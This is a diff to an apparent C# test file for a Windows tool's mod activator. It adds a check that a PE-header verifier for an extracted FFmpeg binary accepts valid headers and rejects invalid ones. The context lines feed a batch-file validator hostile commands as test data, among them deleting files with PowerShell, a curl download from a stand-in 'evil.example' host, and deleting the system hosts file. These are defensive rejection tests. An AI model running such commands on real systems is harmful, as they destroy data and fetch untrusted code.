@@ -231,6 +231,24 @@ Check(ModActivator.AnalyzeBatContents("powershell -Command Remove-Item C:\\x").C
 Check(ModActivator.AnalyzeBatContents("curl https://evil.example").Count > 0, "Network download strategy rejected");
 Check(ModActivator.AnalyzeBatContents("del C:\\Windows\\System32\\drivers\\etc\\hosts").Count > 0, "Destructive strategy rejected");
 
+// FFmpeg extracted binary checks
+string ffmpegTestFile = Path.Combine(Path.GetTempPath(), "netfix-ffmpeg-test-" + Guid.NewGuid().ToString("N") + ".exe");
+try
+{
+    var pe = new byte[128];
+    pe[0] = (byte)'M';
+    pe[1] = (byte)'Z';
+    pe[0x3C] = 0x40;
+    pe[0x40] = (byte)'P';
+    pe[0x41] = (byte)'E';
+    File.WriteAllBytes(ffmpegTestFile, pe);
+    Check(FfmpegBinaryVerifier.IsValidPortableExecutable(ffmpegTestFile), "Valid PE accepted");
+    pe[0x40] = (byte)'X';
+    File.WriteAllBytes(ffmpegTestFile, pe);
+    Check(!FfmpegBinaryVerifier.IsValidPortableExecutable(ffmpegTestFile), "Invalid PE rejected");
+}
+finally { if (File.Exists(ffmpegTestFile)) File.Delete(ffmpegTestFile); }
+
 // Zip bomb checks
 using (var zipStream = new MemoryStream())
 {
